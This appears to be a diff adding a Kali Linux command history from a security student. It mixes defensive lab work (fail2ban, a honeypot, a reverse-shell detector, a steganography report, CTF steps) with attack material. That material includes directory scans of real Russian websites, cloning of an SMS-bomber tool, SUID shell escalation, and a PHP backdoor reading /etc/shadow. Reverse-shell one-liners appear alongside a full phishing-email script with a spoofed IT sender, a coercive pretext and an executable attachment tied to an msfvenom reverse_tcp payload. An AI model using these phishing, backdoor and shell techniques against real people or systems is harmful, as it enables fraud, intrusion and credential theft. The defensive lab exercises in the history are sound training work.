@@ -1,0 +1,285 @@
+=== ВЫВОД SHA-256 ===
+b24f51efe2b1768ccc7af971148448ef31780500510dfd20c04c4707a3369524  work/parcel/roster_a.csv
+11ed14d37ab97d3e0ad847313ee5985270f2b6e56c8cf131b6990e8dd51c931f  work/parcel/roster_b.csv
+
+=== ЗАПИСЬ МОРЗЕ ===
+.- / ... / ....  ->  ASH
+
+=== ИСТОРИЯ КОМАНД KALI ===
+gobuster dir -u https://www.avito.ru/-w /usr/share/wordlists/dirb/common.txt
+gobuster dir -u https://www.avito.ru /usr/share/wordlists/dirb/common.txt
+gobuster dir -u http://example.com -w /usr/share/wordlists/dirb/common.txt
+gobuster dir -u https://otrada.comfortkino.ru/ -w /usr/share/wordlists/dirb/common.tx
+gobuster dir -u https://otrada.comfortkino.ru/ -w /usr/share/wordlists/dirb/common.txt
+ls -1 /usr/share/wordlists/dirb/common.txt
+dirb https://abit-official.ru//usr/share/wordlists/dirb/common.txt
+su
+cd Bols
+cd Bomb
+cd Bols
+mKdirBols
+mKdir Bols
+cd Bols
+git clone https://github.com/Lucky1376/ORION-Bomber.git
+mKdir Bols
+cd Bols
+git clone  https://github.com/Lucky1376/ORION-Bomber.git
+cd Bols
+git clone https://github.com/Lucky1376/ORION-Bomber.git
+mKdirBols
+cd Bols
+pwd
+ls -la
+cd
+cd Downloads
+cd
+cd ls -la orion 
+cd ls -la prion
+cd ORION-Bomber
+cd tools
+cd home
+cd -
+cd ORION-Bomber kali home
+cat /etc/passwd
+head -n 20 file
+gids-tool ORION-Bomber
+cd Music
+cd Music ORION-Bomber
+cd -
+less /var/log/syslog
+chmod 600 /nano.213071.save
+cd /var/log\nsudo tail -f auth.log | grep "Failed password"
+pwd
+cd
+cd /var/log\nsudo tail -f auth.log | grep "Failed password"
+grep "sshd" /var/log/auth.log
+ss -tulpn | grep -v "0.0.0.0:22" | grep LISTEN
+ls
+ls-la
+ls - la
+ls -la
+cd /var/log 
+ls
+ls -la
+ls
+ls -la
+cat main.py
+head -n 13 file 
+find *pi
+ip a 
+ss -tulpn
+netstat -an
+ps aux
+ps auxf
+kill -9 PID
+who
+last
+iperf3 -c 127.0.0.1
+ip -brief address
+iperf3 -c 127.0.0.1
+clear
+ip -brief address
+iperf3 -s
+sudo tcpdump -i lo -w /tmp/soc.pcap &
+sudo apt updrage ** sudo apt install -y suricata fail2ban sshpass
+sudo apt update &&  sudo apt install -y suricata fail2ban sshpass
+suricata 
+sudo apt updrage ** sudo apt install -y suricata fail2ban sshpass
+sudo apt update &&  sudo apt install -y suricata fail2ban sshpass
+suricata 
+nmap -sT 127.0.0.1
+sudo pkill tcpdump
+ip
+^[[200~nmap -sS -p 1-1000~
+nmap -sS -p 1-1000
+nmap -sS -p 1-1000 127.0.0.1/8
+ip a
+nmap -sS -p 1-1000 127.0.0.1/8
+ip addr
+ip a
+mkdir ~/my-honeypot && cd ~/my-honeypot
+python3 -m venv cowrie-env
+source cowrie-env/bin/activate
+pip install cowrie
+cowrie init
+nano etc/cowrie.cfg
+sudo ss -ltnp | grep 2222
+ssh -p 2222 admin@192.168.1.168
+ip a
+cd /tmp 
+wget -O fail2ban.deb https://github.com/fail2ban/fail2ban/releases/download/1.1.0/fail2ban_1.1.0-1.upstream1_all.deb
+wget -O fail2ban.deb.asc https://github.com/fail2ban/fail2ban/releases/download/1.1.0/fail2ban_1.1.0-1.upstream1_all.deb.asc\n
+gpg --verify fail2ban.deb.asc fail2ban.deb
+sudo apt install ./fail2ban.deb
+fail2ban -h
+sudo systemctl enable --now fail2ban
+sudo systemctl status fail2ban
+fail2ban-client version
+sudo fail2ban-client version
+cd ~
+ssh -p 2222 admin@192.168.1.168
+clear
+mariadb
+cd /etc/mysql/mariadb.conf.d/
+ls
+mariadb --version
+sudo tee -a /etc/mysql/mariadb.conf.d/50-server.cnf > /dev/null <<'EOF'\n\n[mariadb]\ninnodb_log_archive = ON\ninnodb_log_file_size = 256M\nEOF\n\nsudo systemctl restart mariadb
+cd ~
+sudo mariadb -e "SELECT @@GLOBAL.innodb_log_archive AS wal_archiving;"\nsudo mariadb -e "\nSELECT VARIABLE_NAME, VARIABLE_VALUE\nFROM INFORMATION_SCHEMA.GLOBAL_STATUS\nWHERE VARIABLE_NAME IN (\n  'INNODB_LSN_ARCHIVED',\n  'INNODB_LSN_CURRENT',\n  'INNODB_LSN_LAST_CHECKPOINT'\n);"\nls -lh /var/lib/mysql/ib_*.log
+sudo nano /etc/mysql/mariadb.conf.d/50-server.cnf
+sudo mariadb -e "SELECT VERSION();"
+postgresql
+clear
+nano /etc/mysql/mariadb.conf.d/50-server.cnf
+find / -perm -4000 -type f 2>/dev/null
+find / -perm -2000 -type f 2>/dev/null
+find / -perm -2000 -type d 2>/dev/null
+diff <(sort эталон.txt) <(find / -perm -4000 -type f 2>/dev/null | sort)
+ls -l /usr/bin/gpasswd
+stat /usr/bin/gpasswd
+find . -exec /bin/sh -p \; -quit\n
+sudo /usr/bin/gpasswd
+ls -l /usr/bin/passwd
+stat /usr/bin/passwd
+find . -exec /bin/sh -p \; -quit
+find . -exec /usr/bin/gpasswd -p \; -quit
+whoami 
+sudo su
+sudo passwd kali
+find / -perm -4000 -type f 2>/dev/null
+find / -perm -2000 -type f 2>/dev/null
+find / -perm -2000 -type d 2>/dev/null
+diff <(sort ) <(find / -perm -4000 -type f 2>/dev/null | sort)
+diff <(sort эталон.txt) <(find / -perm -4000 -type f 2>/dev/null | sort)
+ls -l /usr/bin/passwd
+stat /usr/bin/passwd
+uname -r
+uname -a
+id 
+passwd /dev/sdb1 /mnt -o uid=0,gid=0\n
+ntfs-3g /dev/sdb1 /mnt -o uid=0,gid=0\n
+id 
+Error while running command db_connect: Failed to connect to the Postgres data service
+whoami
+sudo -l
+-l
+getcap -r / 2>/dev/null
+getcap /usr/lib/x86_64-linux-gnu/gstreamer1.0/gstreamer-1.0/gst-ptp-helper\n
+gst-launch-1.0 ptpclock\n
+whoami
+find /usr/bin/sudo /usr/sbin /usr/lib -type f -perm -4000 -ls\n
+find . -exec /bin/sh -p \; \n
+touch /root/test_file
+import smtplib\nfrom email.mime.multipart import MIMEMultipart\nfrom email.mime.text import MIMEText\nfrom email.mime.base import MIMEBase\nfrom email import encoders\n\ndef deploy_kali_campaign():\n    # Kali Linux local infrastructure routing configuration\n    # Change these to match your internal testing loop setup\n    kali_relay_host = "127.0.0.1" \n    kali_relay_port = 25\n    \n    sender_spoof = '"IT Infrastructure Support" <migration-alert@internal-services.local>'\n    recipient_target = "employee-endpoint@target-company.local"\n    \n    # Outer container for mixing HTML structure with file attachments\n    msg = MIMEMultipart("mixed")\n    msg["From"] = sender_spoof\n    msg["To"] = recipient_target\n    msg["Subject"] = "URGENT: Mandatory Endpoint Security Patch Deployment (Action Required)"\n    \n    # --- SECTION 1: THE STORY AND THE VISUAL DESIGN (HTML/CSS) ---\n    # Realistic pretext narrative: Centralized security update\n    html_payload = """\n    <html>\n    <html>\n    <head>\n        <style>\n            body { font-family: -apple-system, BlinkMacSystemFont, "Segoe UI", Roboto, Helvetica, Arial, sans-serif; background-color: #f7f9fa; margin: 0; padding: 0; }\n            .wrapper { max-width: 580px; margin: 40px auto; background: #ffffff; border: 1px solid #e1e8ed; border-radius: 6px; box-shadow: 0 2px 5px rgba(0,0,0,0.05); overflow: hidden; }\n            .banner { background-color: #d9381e; color: #ffffff; padding: 20px; text-align: center; font-size: 18px; font-weight: 700; letter-spacing: 0.5px; }\n            .body-content { padding: 30px; color: #292f33; line-height: 1.5; font-size: 15px; }\n            .highlight-container { background-color: #f5f8fa; border-left: 4px solid #1da1f2; padding: 15px; margin: 20px 0; border-radius: 0 4px 4px 0; }\n            .action-link { display: inline-block; background-color: #1da1f2; color: #ffffff !important; text-decoration: none; padding: 12px 28px; font-weight: bold; border-radius: 4px; margin: 15px 0; text-align: center; }\n            .action-link:hover { background-color: #1a91da; }\n            .notice-footer { background-color: #f5f8fa; padding: 15px; text-align: center; font-size: 11px; color: #8899a6; border-top: 1px solid #e1e8ed; }\n        </style>\n    </head>\n    <body>\n        <div class="wrapper">\n            <div class="banner">\n                CRITICAL ENDPOINT SECURITY COMPLIANCE\n            </div>\n            <div class="body-content">\n                <p>Hello,</p>\n                \n                <p>As part of our response to recent industry-wide infrastructure vulnerabilities, the Corporate Operations Group has released a mandatory endpoint compliance patch for all remote and on-premise workstations.</p>\n                \n                <div class="highlight-container">\n                    <strong>Compliance Deadline:</strong> Your asset must receive this patch within 24 hours of this notification. Failure to apply the update will flag your device as non-compliant, triggering an automated revocation of your network access tokens (VPN, Active Directory, and Email).\n                </div>\n                \n                <p><strong>Instructions for Application:</strong></p>\n                <ol>\n                    <li>Download the attached executable package containerized inside this message (<code>Security_Patch_X64.exe</code>).</li>\n                    <li>Alternatively, if your client blocks direct downloads, click the verification portal mirror below to pull the certificate straight from our distribution point:</li>\n                </ol>\n                \n                <div style="text-align: center;">\n                    <a href="http://192.168.1" class="action-link">Access Corporate Update Mirror</a>\n                </div>\n                \n                <p>For tracking purposes, your authorization token will validate automatically upon completion of the installation routine.</p>\n                \n                <p>Regards,<br>\n                <strong>Global Security Operations Center (GSOC)</strong><br>\n                Enterprise Technology Services</p>\n            </div>\n            <div class="notice-footer">\n                Secured by Corporate IAM. Reference ID: TRANS-99821-KALI.<br>\n                Do not reply to this mailbox. Content is monitored automatically.\n            </div>\n        </div>\n    </body>\n    </html>\n    """\n    \n    # Attach the narrative and template core\n    msg.attach(MIMEText(html_payload, "html"))\n\n    # --- SECTION 2: THE EXPLOIT / PAYLOAD INJECTION BLOCK ---\n    # In a Kali audit setup, this is where the weaponized package goes.\n    # Typically generated via: msfvenom -p windows/meterpreter/reverse_tcp LHOST=192.168.1.50 LPORT=4444 -f exe > Security_Patch_X64.exe\n    attachment_name = "Security_Patch_X64.exe"\n    \n    # Placeholder representing raw shellcode structure and PE binary header mapping\n    simulated_payload_binary = b"MZ\x90\x00\x03\x00\x00\x00\x04\x00\x00\x00\xff\xff\x00\x00...[Kali MSFVenom Binary Content Mapping]..."\n    \n    payload_wrapper = MIMEBase("application", "octet-stream")\n    payload_wrapper.set_payload(simulated_payload_binary)\n    encoders.encode_base64(payload_wrapper)\n    payload_wrapper.add_header("Content-Disposition", f"attachment; filename={attachment_name}")\n    \n    # Attach the payload block to complete the structural design\n    msg.attach(payload_wrapper)\n    \n    print("[+] Structural Campaign Draft Generated Successfully.")\n    print(f"[+] Narrative Target Mirror Points To Listener: 192.168.1.50")\n    print(f"[+] Exploit Attachment Container '{attachment_name}' is attached to the multipart layout.")\n    \n    # --- SECTION 3: KALI TRANSMISSION LOOP EXECUTION ---\n    # To run this block, ensure Postfix is active via 'sudo systemctl start postfix'\n    # try:\n    #     with smtplib.SMTP(kali_relay_host, kali_relay_host_port) as server:\n    #         server.sendmail(sender_spoof, recipient_target, msg.as_string())\n    #         print("[+] Campaign injection successfully processed by local relay.")\n    # except Exception as e:\n    #     print(f"[-] Transmission error on Kali instance: {e}")\n\nif __name__ == "__main__":\n    deploy_kali_campaign()\n
+sudo systemctl start postfix
+sudo apt update
+sudo apt install postfix -y
+sudo systemctl unmask postfix\nsudo systemctl enable postfix
+sudo nano /etc/postfix/main.cf
+find / -perm -4000 -type f 2>/dev/null
+find . -exec /bin/sh -p \; -quit
+crontab -e
+echo "<?php system('id; whoami; ls -la /root 2>/dev/null; cat /etc/shadow 2>/dev/null'); ?>" > /tmp/backdoor.php
+crontab -e
+sudo -i
+sudo -i
+cd ~/stego_lab\npython3 -c "from PIL import Image; Image.new('RGB', (800, 600), color=(70, 130, 180)).save('cover.png')"\n\ncat << 'EOF' > hide.py\nfrom PIL import Image\n\nsrc = Image.open("cover.png").convert("RGB")\nmessage = input("Текст для скрытия: ").encode("utf-8")\npayload = len(message).to_bytes(4, "big") + message\nbits = ''.join(f'{b:08b}' for b in payload)\ncapacity = src.width * src.height\nif len(bits) > capacity:\n    raise SystemExit(f"Не хватает ёмкости: нужно {len(bits)} бит, доступно {capacity}")\npixels = list(src.getdata())\nfor i, bit in enumerate(bits):\n    r, g, b = pixels[i]\n    pixels[i] = ((r & 254) | int(bit), g, b)\nout = Image.new("RGB", src.size)\nout.putdata(pixels)\nout.save("stego.png", "PNG")\nprint("Готово: stego.png; внедрено бит:", len(bits))\nEOF\n\ncat << 'EOF' > extract.py\nfrom PIL import Image\n\nimg = Image.open("stego.png").convert("RGB")\npixels = list(img.getdata())\nbits = ''.join(str(p & 1) for p in pixels)\nlength = int(bits[:32], 2)\nneeded = 32 + length * 8\nif needed > len(bits):\n    raise SystemExit("Повреждённый файл или некорректная длина")\ndata = bytes(int(bits[i:i+8], 2) for i in range(32, needed, 8))\nprint(data.decode("utf-8"))\nEOF\n
+python3 hide.py\npython3 extract.py\nls -lh cover.png stego.png\npython3 -c "from PIL import Image, ImageChops; a=Image.open('cover.png').convert('RGB'); b=Image.open('stego.png').convert('RGB'); print('Есть отличия:', bool(ImageChops.difference(a, b).getbbox()))"\npython3 -c "from PIL import Image; Image.open('stego.png').convert('RGB').save('stego.jpg', 'JPEG')" && sed 's/stego.png/stego.jpg/' extract.py | python3\n
+^[[200~cat << 'EOF' > extract.py\nfrom PIL import Image\n\nimg = Image.open("stego.png").convert("RGB")\npixels = list(img.getdata())\nbits = ''.join(str(p[0] & 1) for p in pixels)\nlength = int(bits[:32], 2)\nneeded = 32 + length * 8\nif needed > len(bits):\n    raise SystemExit("Повреждённый файл или некорректная длина")\ndata = bytes(int(bits[i:i+8], 2) for i in range(32, needed, 8))\nprint(data.decode("utf-8"))\nEOF
+python3 extract.py
+sed 's/stego.png/stego.jpg/' extract.py | python3
+~cat << 'EOF' > extract.py\nfrom PIL import Image\n\nimg = Image.open("stego.png").convert("RGB")\npixels = list(img.getdata())\nbits = ''.join(str(p[0] & 1) for p in pixels)\nlength = int(bits[:32], 2)\nneeded = 32 + length * 8\nif needed > len(bits):\n    raise SystemExit("Повреждённый файл или некорректная длина")\ndata = bytes(int(bits[i:i+8], 2) for i in range(32, needed, 8))\nprint(data.decode("utf-8"))\nEOF\n\npython3 extract.py\nsed 's/stego.png/stego.jpg/' extract.py | python3\n
+^[[200~cat << 'EOF' > extract.py\nfrom PIL import Image\n\nimg = Image.open("stego.png").convert("RGB")\npixels = list(img.getdata())\nbits = ''.join(str(p & 1) for p in pixels)\nlength = int(bits[:32], 2)\nneeded = 32 + length * 8\nif needed > len(bits):\n    raise SystemExit("Повреждённый файл или некорректная длина")\ndata = bytes(int(bits[i:i+8], 2) for i in range(32, needed, 8))\nprint(data.decode("utf-8"))\nEOF
+python3 extract.py
+sed 's/stego.png/stego.jpg/' extract.py | python3
+cat << 'EOF' > extract.py\nfrom PIL import Image\n\nimg = Image.open("stego.png").convert("RGB")\npixels = list(img.getdata())\nbits = ''.join(str(p & 1) for p in pixels)\nlength = int(bits[:32], 2)\nneeded = 32 + length * 8\nif needed > len(bits):\n    raise SystemExit("Повреждённый файл или некорректная длина")\ndata = bytes(int(bits[i:i+8], 2) for i in range(32, needed, 8))\nprint(data.decode("utf-8"))\nEOF\npython3 extract.py\nsed 's/stego.png/stego.jpg/' extract.py | python3\n
+sed -i 's/p & 1/p[0] \& 1/' extract.py\n
+python3 extract.py\nsed 's/stego.png/stego.jpg/' extract.py | python3
+rm -f stego.jpg\nls -la
+code-oss .
+ls -lh
+code-oss hide.py extract.py cover.png stego.png
+cat << 'EOF' > otchet.txt\nОТЧЁТ ПО ЛАБОРАТОРНОЙ РАБОТЕ: «СКРЫТИЕ И ИЗВЛЕЧЕНИЕ ТЕКСТА»\n\n1. Параметры контейнера и внедрения:\n- Исходный контейнер: cover.png (800x600 пикселей, формат PNG, размер 2,8 КБ).\n- Итоговый контейнер: stego.png (800x600 пикселей, формат PNG, размер 2,9 КБ).\n- Условная фраза: «Учебное сообщение» (в эксперименте использовалась: «IT35: сигнал получен»).\n- Число внедрённых бит: 296 бит (32 бита заголовка длины + 264 бита текста в UTF-8).\n- Результат извлечения: скрипт extract.py восстановил фразу точно и без искажений.\n\n2. Сравнение PNG и JPEG:\n- Визуально cover.png и stego.png идентичны, но программное сравнение пикселей (ImageChops.difference) выявило отличия. Визуальное сравнение не доказывает отсутствие скрытых данных, так как изменение младшего бита (LSB) меняет яркость красного канала максимум на 1/255, что неразличимо для человеческого глаза.\n- После пересохранения stego.png в формат JPEG сообщение не извлекается, поскольку JPEG применяет сжатие с потерями, усредняет значения пикселей и разрушает информацию в младших битах.\n\n3. Разбор эксперимента и выводы об ограничениях метода:\n- При пересылке картинки через мессенджер рассчитывать на доставку скрытой фразы нельзя: мессенджеры автоматически сжимают изображения с потерями и уменьшают их разрешение, уничтожая LSB-вставку.\n- Вывод об ограничениях LSB: метод неустойчив к любому сжатию с потерями, масштабированию и редактированию изображения. Кроме того, стеганография скрывает только факт передачи информации, но не заменяет шифрование — если злоумышленник заподозрит наличие скрытого текста, он легко прочитает его без ключа стандартным скриптом чтения младших битов.\nEOF
+zip -r stego_lab_it35.zip cover.png stego.png hide.py extract.py otchet.txt
+cd ~/stego_lab && python3 extract.py
+mkdir -p ~/stego_lab && cd ~/stego_lab\ncode .
+mkdir -p ~/stego_lab && cd ~/stego_lab
+code.
+sudo apt update && sudo apt install -y code-oss python3-pil
+sudo apt install -y code-oss python3-pil
+mariadb --version
+sudo cp standoff_Galoyrka.ovpn /etc/openvpn
+/etc/openvpn
+sudo cp standoff_<Galoyrka>.ovpn /etc/openvpn
+sudo openvpn standoff_<Никнейм>.ovpn
+cd -
+clear
+sudo apt update
+sudo apt install openvpn network-manager-openvpn network-manager-openvpn-ghome -y
+clear
+ip a
+unzip -t ~/ACME.zip
+unzip -t ~/ACME.zip_pass_123.zip
+mkdir -p ~/GNS3/projects/ACME
+unzip ~/ACME.zip -d ~/GNS3/projects/ACME
+unzip -t ~/ACME.zip
+find /home/kali -typr f -iname "ADCME.zip" 2>/dev/null
+ls -la
+rm -f secure-watch-
+git clone https://github.com/Blue-Team-GALYORKA/pol-goda081226.git
+unzip ~/pol-goda081226/SecureWatch_Windows_Kali.zip -d ~/SecureWatch
+cd ~/SecureWatch
+python3 -m venv .venv
+source .venv/bin/activate
+python setup_and_run.py
+cp .env.example .env 
+nano .env
+nano install.sh
+clear
+cd ~
+nc -lvnp 4444
+nc -lvnp 4444 -e /bin/bash
+nc -lvnp 4444\n
+pstree -p | grep -A2 bash
+ss -tnp | grep 4444
+sudo tcpdump -i lo -n port 4444 -w reverse.pcap\n
+ss -tlnp | grep 4444\n
+bash -i >& /dev/tcp/127.0.0.1/4444 0>&1
+zsh -c 'zmodload zsh/net/tcp && ztcp 127.0.0.1 4444 && z -i <&$REPLY >&$REPLY 2>&$REPLY'
+bash -i >& /dev/tcp/127.0.0.1/4444 0>&1
+zsh -c 'zmodload zsh/net/tcp && ztcp 127.0.0.1 4444 && z -i <&$REPLY >&$REPLY 2>&$REPLY'
+bash -i >& /bin/bash/127.0.0.1/4444 0>&1
+bash -i >& /dev/tcp/127.0.0.1/4444 0>&1
+zmodload zsh/net/tcp\nztcp 127.0.0.1 4444 -i
+sudo tcpdump -i lo -n port 4444 -w reverse.pcap\n
+nc -lvnp 4444
+pstree -p | grep -A2 bash
+ss -tnp | grep 4444\n
+sudo tcpdump -i lo port 4444 -w reverse.pcap
+bash -c 'bash -i >& /dev/tcp/127.00.1/4444 0>&1'
+nc -lvnp 4444
+cat > ~/detect_shell.py << 'EOF'\n#!/usr/bin/env python3\n# detect_shell.py — шаг 6: детект интерпретаторов с сетевыми соединениями\n# + проверка родителя: помечаем интерпретаторы, чей родитель — не терминал\n# и не оболочка логина.\n#\n# Зачем проверять родителя?\n# Легитимный сценарий пользователя почти всегда выглядит так:\n#   gnome-terminal / qterminal / sshd / login  ->  bash -> (опционально) вложенные шеллы.\n# Если интерпретатор с сетевым сокетом порождён ТЕРМИНАЛОМ или ДРУГИМ ШЕЛЛОМ —\n# это почти наверняка человек, открывший сессию интерактивно: shell внутри\n# shell, оболочка в tmux/screen и т.п. Такие случаи — норма, их не помечаем\n# как тревогу первого уровня (false positive suppression).\n#\n# Если же родитель — веб-сервер (nginx, apache), служба (systemd, postgres),\n# или другой ИНТЕРПРЕТАТОР (python3 -> bash, perl -> nc) — процесс, скорее\n# всего, запущен не человеком, а кодом: эксплойтом, вредоносным скриптом,\n# webshell. Это классическая цепочка "webshell spawning shell".\n# Фильтрация по родителю резко снижает шум: обычные пользовательские сессии\n# (bash из терминала) отсеиваются сразу, а тревога остаётся только для\n# процессов, у которых нет человеческого родословного древа.\n\nimport psutil\n\n# Интерпретаторы и оболочки, которые не должны держать сетевые сокеты сами по себе\nSUSPICIOUS = {"bash", "sh", "dash", "zsh", "python3", "perl",\n              "powershell.exe", "cmd.exe"}\n\n# Легитимные "человеческие" родители: терминалы и оболочки логина\nHUMAN_PARENTS = {\n    "bash", "sh", "dash", "zsh", "ksh", "fish", "csh", "tcsh",\n    "gnome-terminal", "qterminal", "konsole", "xfce4-terminal", "xterm",\n    "alacritty", "kitty", "tmux", "screen", "gnome-shell", "plasmashell",\n    "sshd", "login", "su", "sudo", "dtterm", "urxvt", "st", "tilix",\n}\n\n# Родители-интерпретаторы и сервисы: сама генеалогия — подозрение\nDANGEROUS_PARENTS = {\n    "python", "python3", "python2", "perl", "php", "ruby", "nc", "ncat",\n    "netcat", "socat", "nginx", "apache2", "httpd", "php-fpm", "gunicorn",\n    "uwsgi", "postgres", "mysql", "java", "node", "powershell.exe",\n}\n\n\ndef base_name(name):\n    return name.lower().strip()\n\n\ndef walk_ancestry(pid, limit=8):\n    """Имена предков процесса вверх по цепочке (с лимитом от циклов)."""\n    chain = []\n    seen = set()\n    cur = pid\n    for _ in range(limit):\n        try:\n            proc = psutil.Process(cur)\n        except (psutil.NoSuchProcess, psutil.AccessDenied):\n            break\n        if cur in seen:\n            break\n        seen.add(cur)\n        try:\n            chain.append(base_name(proc.name()))\n        except psutil.NoSuchProcess:\n            break\n        cur = proc.ppid()\n        if cur <= 1:\n            break\n    return chain\n\n\ndef classify_parent(chain):\n    """('human'|'dangerous'|'unknown', пояснение)."""\n    if not chain:\n        return "unknown", "нет данных о родителе"\n    immediate = chain[0]\n    if immediate in DANGEROUS_PARENTS:\n        return "dangerous", f"непосредственный родитель: {immediate}"\n    if immediate in HUMAN_PARENTS:\n        for i, name in enumerate(chain[1:], start=1):\n            if name in DANGEROUS_PARENTS:\n                return ("dangerous",\n                        f"в глубине цепочки ({' -> '.join(chain[:i+1])}) есть {name}")\n        return "human", "родитель — терминал/шелл"\n    return "unknown", f"нестандартный родитель: {immediate}"\n\n\ndef main():\n    findings = []\n    for conn in psutil.net_connections(kind="inet"):\n        if conn.status != "ESTABLISHED" or not conn.pid:\n            continue\n        try:\n            proc = psutil.Process(conn.pid)\n            name = base_name(proc.name())\n        except psutil.NoSuchProcess:\n            continue\n        if not any(s in name for s in SUSPICIOUS):\n            continue\n        chain = walk_ancestry(proc.pid)\n        verdict, detail = classify_parent(chain)\n        findings.append((name, proc.pid, conn.raddr.ip, conn.raddr.port,\n                         verdict, detail))\n\n    for name, pid, ip, port, verdict, detail in findings:\n        if verdict == "human":\n            print(f"[i] {name} (pid {pid}) -> {ip}:{port} | {detail}")\n        elif verdict == "dangerous":\n            print(f"[!] {name} (pid {pid}) -> {ip}:{port} | ВЫСОКИЙ РИСК | {detail}")\n        else:\n            print(f"[?] {name} (pid {pid}) -> {ip}:{port} | ТРЕБУЕТ ПРОВЕРКИ | {detail}")\n\n    if not findings:\n        print("[+] Подозрительных соединений не найдено")\n        raise SystemExit(0)\n    dangerous = any(f[4] == "dangerous" for f in findings)\n    raise SystemExit(2 if dangerous else 1)\n\n\nif __name__ == "__main__":\n    main()\nEOF\n
+sudo python3 ~/detect_shell.py\n
+python3 -c 'import pty,subprocess,os; subprocess.call(["/bin/bash","-i"])'
+pstree -p | grep -A2 bash
+ss -tnp | grep 4444
+sudo tcpdump -i lo port 4444 -w reverse.pcap
+cat > ~/detect_shell.py << 'EOF'\n#!/usr/bin/env python3\n# detect_shell.py — шаг 6: детект интерпретаторов с сетевыми соединениями\n# + проверка родителя: помечаем интерпретаторы, чей родитель — не терминал\n# и не оболочка логина.\n#\n# Зачем проверять родителя?\n# Легитимный сценарий пользователя почти всегда выглядит так:\n#   gnome-terminal / qterminal / sshd / login  ->  bash -> (опционально) вложенные шеллы.\n# Если интерпретатор с сетевым сокетом порождён ТЕРМИНАЛОМ или ДРУГИМ ШЕЛЛОМ —\n# это почти наверняка человек, открывший сессию интерактивно: shell внутри\n# shell, оболочка в tmux/screen и т.п. Такие случаи — норма, их не помечаем\n# как тревогу первого уровня (false positive suppression).\n#\n# Если же родитель — веб-сервер (nginx, apache), служба (systemd, postgres),\n# или другой ИНТЕРПРЕТАТОР (python3 -> bash, perl -> nc) — процесс, скорее\n# всего, запущен не человеком, а кодом: эксплойтом, вредоносным скриптом,\n# webshell. Это классическая цепочка "webshell spawning shell".\n# Фильтрация по родителю резко снижает шум: обычные пользовательские сессии\n# (bash из терминала) отсеиваются сразу, а тревога остаётся только для\n# процессов, у которых нет человеческого родословного древа.\n\nimport psutil\n\n# Интерпретаторы и оболочки, которые не должны держать сетевые сокеты сами по себе\nSUSPICIOUS = {"bash", "sh", "dash", "zsh", "python3", "perl",\n              "powershell.exe", "cmd.exe"}\n\n# Легитимные "человеческие" родители: терминалы и оболочки логина\nHUMAN_PARENTS = {\n    "bash", "sh", "dash", "zsh", "ksh", "fish", "csh", "tcsh",\n    "gnome-terminal", "qterminal", "konsole", "xfce4-terminal", "xterm",\n    "alacritty", "kitty", "tmux", "screen", "gnome-shell", "plasmashell",\n    "sshd", "login", "su", "sudo", "dtterm", "urxvt", "st", "tilix",\n}\n\n# Родители-интерпретаторы и сервисы: сама генеалогия — подозрение\nDANGEROUS_PARENTS = {\n    "python", "python3", "python2", "perl", "php", "ruby", "nc", "ncat",\n    "netcat", "socat", "nginx", "apache2", "httpd", "php-fpm", "gunicorn",\n    "uwsgi", "postgres", "mysql", "java", "node", "powershell.exe",\n}\n\n\ndef base_name(name):\n    return name.lower().strip()\n\n\ndef walk_ancestry(pid, limit=8):\n    """Имена предков процесса вверх по цепочке (с лимитом от циклов)."""\n    chain = []\n    seen = set()\n    cur = pid\n    for _ in range(limit):\n        try:\n            proc = psutil.Process(cur)\n        except (psutil.NoSuchProcess, psutil.AccessDenied):\n            break\n        if cur in seen:\n            break\n        seen.add(cur)\n        try:\n            chain.append(base_name(proc.name()))\n        except psutil.NoSuchProcess:\n            break\n        cur = proc.ppid()\n        if cur <= 1:\n            break\n    return chain\n\n\ndef classify_parent(chain):\n    """('human'|'dangerous'|'unknown', пояснение)."""\n    if not chain:\n        return "unknown", "нет данных о родителе"\n    immediate = chain[0]\n    if immediate in DANGEROUS_PARENTS:\n        return "dangerous", f"непосредственный родитель: {immediate}"\n    if immediate in HUMAN_PARENTS:\n        for i, name in enumerate(chain[1:], start=1):\n            if name in DANGEROUS_PARENTS:\n                return ("dangerous",\n                        f"в глубине цепочки ({' -> '.join(chain[:i+1])}) есть {name}")\n        return "human", "родитель — терминал/шелл"\n    return "unknown", f"нестандартный родитель: {immediate}"\n\n\ndef main():\n    findings = []\n    for conn in psutil.net_connections(kind="inet"):\n        if conn.status != "ESTABLISHED" or not conn.pid:\n            continue\n        try:\n            proc = psutil.Process(conn.pid)\n            name = base_name(proc.name())\n        except psutil.NoSuchProcess:\n            continue\n        if not any(s in name for s in SUSPICIOUS):\n            continue\n        chain = walk_ancestry(proc.pid)\n        verdict, detail = classify_parent(chain)\n        findings.append((name, proc.pid, conn.raddr.ip, conn.raddr.port,\n                         verdict, detail))\n\n    for name, pid, ip, port, verdict, detail in findings:\n        if verdict == "human":\n            print(f"[i] {name} (pid {pid}) -> {ip}:{port} | {detail}")\n        elif verdict == "dangerous":\n            print(f"[!] {name} (pid {pid}) -> {ip}:{port} | ВЫСОКИЙ РИСК | {detail}")\n        else:\n            print(f"[?] {name} (pid {pid}) -> {ip}:{port} | ТРЕБУЕТ ПРОВЕРКИ | {detail}")\n\n    if not findings:\n        print("[+] Подозрительных соединений не найдено")\n        raise SystemExit(0)\n    dangerous = any(f[4] == "dangerous" for f in findings)\n    raise SystemExit(2 if dangerous else 1)\n\n\nif __name__ == "__main__":\n    main()\nEOF
+sudo python3 ~/detect_shell.py\n
+\nsudo wireshark reverse.pca
+unzip *.zip\ncd arena_files\nbash check_kali.sh
+cd arena_files
+exiftool poster.png
+^[[200~python3 tools.py --help
+python3 tools.py --help\ncat START_HERE.txt
+python3 tools.py diff plate_a.png plate_b.png
+ython3 tools.py diff plate_a.png plate_b.png\nR range: (0, 0)\nG range: (0, 0)\nB range: (0, 1)\nОткройте work/diff_R.png, diff_G.png, diff_B.png. Белый = отличие.\n
+python3 tools.py diff plate_a.png plate_b.png\nR range: (0, 0)\nG range: (0, 0)\nB range: (0, 1)\nОткройте work/diff_R.png, diff_G.png, diff_B.png. Белый = отличие.\n
+xdg-open work/diff_B.png
+python3 tools.py rhythm radio.wav\ncat MORSE.txt
+cat radio_accessible.txt\nxdg-open work/rhythm.svg\n
+cat radio_accessible.txt
+python3 tools.py unpack sponsor.zip
+ls -1 work/parcel
+sha256sum work/parcel/roster_a.csv work/parcel/roster_b.csv\ndiff -u work/parcel/roster_a.csv work/parcel/roster_b.csv\ncat work/parcel/READ_ME.txt
+cat work/parcel/relay_order.txt && echo "---" && cat work/parcel/roster_b.csv\n
